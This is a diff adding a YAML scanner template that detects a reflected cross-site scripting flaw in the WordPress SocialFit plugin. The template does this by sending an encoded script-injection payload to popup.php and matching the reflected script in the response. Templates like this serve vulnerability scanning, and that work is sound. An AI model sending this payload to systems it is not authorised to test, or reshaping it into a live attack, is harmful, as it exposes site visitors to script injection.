@@ -1,0 +1,39 @@
+id: wp-socialfit-xss
+info:
+  name: WordPress SocialFit - Cross-Site Scripting
+  severity: high
+  tags:
+  - wordpress
+  - wp
+  - xss
+  - wp-plugin
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/socialfit/popup.php?service=googleplus&msg=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <title>Google+
+    - window.___gcfg
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
